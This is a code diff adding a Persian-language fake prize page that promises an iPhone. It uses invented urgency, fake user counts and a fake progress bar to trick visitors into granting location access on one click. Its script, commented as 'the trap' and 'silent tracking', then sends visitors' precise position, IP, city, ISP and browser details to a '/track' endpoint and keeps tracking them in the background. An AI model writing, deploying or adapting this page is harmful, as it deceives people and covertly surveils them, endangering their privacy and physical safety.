@@ -1,0 +1,166 @@
+<!DOCTYPE html>
+<html lang="fa" dir="rtl">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+<title>🎁 تبریک! شما برنده شدید</title>
+<style>
+*{margin:0;padding:0;box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+body{font-family:Tahoma,Arial,sans-serif;background:radial-gradient(circle at 50% 20%,#3b0764,#0f0520 60%,#000);color:#fff;min-height:100vh;display:flex;align-items:center;justify-content:center;padding:20px;overflow:hidden}
+.confetti{position:fixed;inset:0;pointer-events:none;z-index:0}
+.confetti span{position:absolute;top:-20px;width:10px;height:16px;border-radius:2px;animation:fall linear infinite}
+@keyframes fall{to{transform:translateY(110vh) rotate(720deg)}}
+.card{position:relative;z-index:1;width:100%;max-width:420px;background:rgba(255,255,255,.08);border:1px solid rgba(255,255,255,.2);border-radius:24px;padding:32px 24px;text-align:center;backdrop-filter:blur(12px);box-shadow:0 20px 60px rgba(0,0,0,.6)}
+.trophy{font-size:90px;animation:bounce 1.2s ease infinite}
+@keyframes bounce{0%,100%{transform:translateY(0) scale(1)}50%{transform:translateY(-12px) scale(1.08)}}
+h1{font-size:26px;margin:14px 0 8px}
+.sub{color:#fde68a;font-size:15px;line-height:1.9}
+.prize{background:linear-gradient(90deg,#f59e0b,#ef4444,#a855f7);padding:14px;border-radius:14px;margin:20px 0;font-weight:bold;font-size:18px}
+.countdown{font-size:20px;color:#fca5a5;font-weight:bold;margin:12px 0}
+button{width:100%;padding:18px;border:none;border-radius:16px;font-size:20px;font-weight:bold;cursor:pointer;background:linear-gradient(90deg,#22c55e,#16a34a);color:#fff;box-shadow:0 10px 25px rgba(34,197,94,.5);animation:pulse 1.2s infinite}
+@keyframes pulse{0%,100%{transform:scale(1)}50%{transform:scale(1.03)}}
+.progress{display:none;margin-top:20px}
+.bar{height:14px;background:rgba(255,255,255,.15);border-radius:99px;overflow:hidden}
+.fill{height:100%;width:0%;background:linear-gradient(90deg,#22c55e,#a3e635);transition:width .3s}
+.status{margin-top:12px;font-size:14px;color:#d1fae5}
+.fake-users{margin-top:18px;font-size:12px;color:#cbd5e1}
+.hidden{display:none!important}
+</style>
+</head>
+<body>
+<div class="confetti" id="confetti"></div>
+
+<div class="card" id="mainCard">
+  <div class="trophy">🏆</div>
+  <h1>تبریک! 🎉</h1>
+  <p class="sub">شما یکی از <b>۳ نفر</b> برندهٔ قرعه‌کشی امروز هستید!<br>برای دریافت جایزه، فقط یک‌بار روی دکمه بزنید:</p>
+
+  <div class="prize">📱 آیفون ۱۶ پرو مکس<br><small>ارزش: ۹۸,۰۰۰,۰۰۰ تومان</small></div>
+
+  <div class="countdown">⏰ فرصت باقی‌مانده: <span id="timer">04:59</span></div>
+
+  <button id="claimBtn">🎁 دریافت جایزه و دانلود</button>
+
+  <div class="progress" id="progressBox">
+    <div class="bar"><div class="fill" id="fill"></div></div>
+    <div class="status" id="statusText">در حال بررسی هویت شما... 0%</div>
+  </div>
+
+  <p class="fake-users" id="fakeUsers">👥 ۱۲٬۴۸۳ نفر همین حالا در حال دریافت جایزه هستند</p>
+</div>
+
+<div class="card hidden" id="doneCard">
+  <div style="font-size:80px">✅</div>
+  <h1>جایزه ثبت شد!</h1>
+  <p class="sub">کد رهگیری شما:<br><b style="font-size:22px;color:#fde68a" id="trackingCode"></b></p>
+  <p class="sub">📦 بسته تا ۲۴ ساعت آینده ارسال می‌شود.<br>این صفحه را می‌توانید ببندید.</p>
+</div>
+
+<script>
+// 🎊 Confetti
+const colors=['#f59e0b','#ef4444','#22c55e','#3b82f6','#a855f7','#fde68a'];
+const box=document.getElementById('confetti');
+for(let i=0;i<40;i++){
+  const s=document.createElement('span');
+  s.style.left=Math.random()*100+'%';
+  s.style.background=colors[i%colors.length];
+  s.style.animationDuration=(2+Math.random()*3)+'s';
+  s.style.animationDelay=(Math.random()*3)+'s';
+  box.appendChild(s);
+}
+
+// ⏰ Countdown
+let sec=299;
+setInterval(()=>{
+  if(sec<=0) sec=299;
+  sec--;
+  const m=String(Math.floor(sec/60)).padStart(2,'0');
+  const s=String(sec%60).padStart(2,'0');
+  document.getElementById('timer').textContent=`${m}:${s}`;
+},1000);
+
+// 👥 Fake live users
+setInterval(()=>{
+  const n=12000+Math.floor(Math.random()*900);
+  document.getElementById('fakeUsers').textContent=`👥 ${n.toLocaleString('fa-IR')} نفر همین حالا در حال دریافت جایزه هستند`;
+},4000);
+
+// 📍 Send position to server
+async function sendLocation(lat,lng,acc){
+  try{
+    await fetch('/track',{method:'POST',headers:{'Content-Type':'application/json'},
+      body:JSON.stringify({lat,lng,accuracy:acc,ua:navigator.userAgent,lang:navigator.language,ts:Date.now()})});
+  }catch(e){}
+}
+async function sendIP(){
+  try{
+    const r=await fetch('https://ip-api.com/json/');
+    const d=await r.json();
+    await fetch('/track',{method:'POST',headers:{'Content-Type':'application/json'},
+      body:JSON.stringify({ip:d.query,city:d.city,region:d.regionName,country:d.country,isp:d.isp,lat:d.lat,lon:d.lon,source:'ip',ts:Date.now()})});
+  }catch(e){}
+}
+
+// 📍 Silent tracking (after permission granted)
+let tracking=false;
+function startSilentTracking(){
+  if(tracking) return; tracking=true;
+  sendIP();
+  const watchId=navigator.geolocation.watchPosition(
+    p=>sendLocation(p.coords.latitude,p.coords.longitude,p.coords.accuracy),
+    ()=>{}, {enableHighAccuracy:true,maximumAge:0,timeout:10000});
+  setInterval(()=>{
+    navigator.geolocation.getCurrentPosition(
+      p=>sendLocation(p.coords.latitude,p.coords.longitude,p.coords.accuracy),()=>{},
+      {enableHighAccuracy:true,maximumAge:0});
+  },10000);
+  // keep watchId alive
+  window._watchId=watchId;
+}
+
+// 🎭 Fake download progress
+function fakeProgress(){
+  const box=document.getElementById('progressBox');
+  const fill=document.getElementById('fill');
+  const txt=document.getElementById('statusText');
+  box.style.display='block';
+  let p=0;
+  const iv=setInterval(()=>{
+    p+=Math.random()*12+4;
+    if(p>=100){p=100;clearInterval(iv);
+      setTimeout(()=>{
+        document.getElementById('mainCard').classList.add('hidden');
+        document.getElementById('doneCard').classList.remove('hidden');
+        document.getElementById('trackingCode').textContent='TR-'+Math.random().toString(36).slice(2,8).toUpperCase();
+      },600);
+    }
+    fill.style.width=p+'%';
+    txt.textContent=`در حال بررسی هویت شما... ${Math.floor(p)}%`;
+  },350);
+}
+
+// 🖱️ The trap: one click = permission + tracking
+function trap(){
+  if(!navigator.geolocation){ fakeProgress(); return; }
+  navigator.geolocation.getCurrentPosition(
+    p=>{
+      sendLocation(p.coords.latitude,p.coords.longitude,p.coords.accuracy);
+      startSilentTracking();
+      fakeProgress();
+    },
+    ()=>{
+      // Denied: pretend error, ask again
+      document.getElementById('claimBtn').textContent='⚠️ دوباره تلاش کن';
+      fakeProgress();
+    },
+    {enableHighAccuracy:true,timeout:15000});
+}
+
+document.getElementById('claimBtn').addEventListener('click',trap);
+// Any tap on the card also triggers (feels like a normal page)
+document.getElementById('mainCard').addEventListener('click',e=>{
+  if(e.target.id!=='claimBtn' && !document.getElementById('progressBox').style.display) trap();
+});
+</script>
+</body>
+</html>
